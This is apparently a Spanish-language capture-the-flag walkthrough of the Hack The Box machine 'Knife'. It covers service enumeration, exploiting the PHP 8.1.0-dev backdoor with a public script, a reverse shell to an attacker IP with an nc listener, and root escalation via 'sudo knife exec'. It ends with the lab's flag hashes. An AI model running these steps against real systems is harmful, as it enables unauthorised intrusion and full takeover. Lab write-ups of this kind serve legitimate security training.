@@ -1,0 +1,102 @@
+IP > 10.129.106.71
+
+1️⃣ Enumerar los servicios con NMAP
+
+    sudo nmap -sVC 10.129.106.71 -Pn
+
+        PORT   STATE SERVICE VERSION
+        22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.2 (Ubuntu Linux; protocol 2.0)
+        | ssh-hostkey: 
+        |   3072 be:54:9c:a3:67:c3:15:c3:64:71:7f:6a:53:4a:4c:21 (RSA)
+        |   256 bf:8a:3f:d4:06:e9:2e:87:4e:c9:7e:ab:22:0e:c0:ee (ECDSA)
+        |_  256 1a:de:a1:cc:37:ce:53:bb:1b:fb:2b:0b:ad:b3:f6:84 (ED25519)
+        80/tcp open  http    Apache httpd 2.4.41 ((Ubuntu))
+        |_http-server-header: Apache/2.4.41 (Ubuntu)
+        |_http-title:  Emergent Medical Idea
+
+2️⃣ Añadir el nombre del dominio a la IP y abrir la web en el navegador
+
+    sudo nano /etc/hosts
+
+        10.129.106.71 knife.htb
+
+3️⃣ Enumerar posibles directorios disponibles
+
+    gobuster dir -u http://10.129.106.71 -w /usr/share/wordlists/dirb/common.txt
+
+        .hta                 (Status: 403) [Size: 278]
+        .htaccess            (Status: 403) [Size: 278]
+        .htpasswd            (Status: 403) [Size: 278]
+        index.php            (Status: 200) [Size: 5815]
+        server-status        (Status: 403) [Size: 278]
+
+4️⃣ Descubrir las tecnologías que utiliza la web
+
+    whatweb 10.129.106.71
+
+        http://10.129.106.71 
+        [200 OK] Apache[2.4.41], 
+        Country[RESERVED][ZZ], 
+        HTML5, 
+        HTTPServer[Ubuntu Linux][Apache/2.4.41 (Ubuntu)], 
+        IP[10.129.106.71], 
+        PHP[8.1.0-dev], 
+        Script, 
+        Title[Emergent Medical Idea], 
+        X-Powered-By[PHP/8.1.0-dev]
+
+    También se puede ver desde BurpSuite al ver la Response de la petición
+
+5️⃣ Buscar en internet sobre la vesión 8.1.0-dev de PHP 
+
+    Nos dice que es una versión de desarrollo de PHP conocida por haber incluido una puerta trasera (backdoor) maliciosa el 28 de marzo de 2021.
+
+    https://github.com/flast101/php-8.1.0-dev-backdoor-rce/tree/main
+
+6️⃣ Descargar el repositorio que encontramos 
+
+    git clone https://github.com/flast101/php-8.1.0-dev-backdoor-rce.git
+
+7️⃣ Ejecutar el fichero backdoor_php_8.1.0-dev.py
+
+    python3 backdoor_php_8.1.0-dev.py
+
+    Introducimos la URL > http://10.129.106.71
+
+7️⃣.1️⃣ Ejecutar el fichero revshell_php_8.1.0-dev.py (versión más estable)
+
+    Ejecutamos en otra terminal un listener 
+
+        nc -lnvp 4444
+
+    Y en otra ejecutamos el siguiente script con los argumentos: 
+
+        python3 revshell_php_8.1.0-dev.py http://10.129.106.71 10.10.14.79 4444
+
+8️⃣ Obtención de la user.txt
+
+    9fe0cd713c0107c4ebdf629d9c938316
+
+9️⃣ Ver la ruta completa del binario para la escalada de privilegios 
+
+    sudo -l
+
+        (root) NOPASSWD: /usr/bin/knife
+
+1️⃣0️⃣ Buscar información sobre el binario knife
+
+    En la web https://gtfobins.org/gtfobins/knife/ nos dice lo siguiente:
+
+        knife exec -E '...'
+
+    Por lo que hay que Introducir lo siguiente: 
+
+        sudo /usr/bin/knife exec -E 'exec "/bin/sh"'
+
+        · sudo > permisos de administrador
+        · /usr/bin/knife > ruta de knife
+        · "/bin/sh" > Es la shell estándar de Unix/Linux
+
+1️⃣1️⃣ Se obtiene la root.txt
+
+    ddb85ebe0d2eb52ab21dc4a75201bdb6
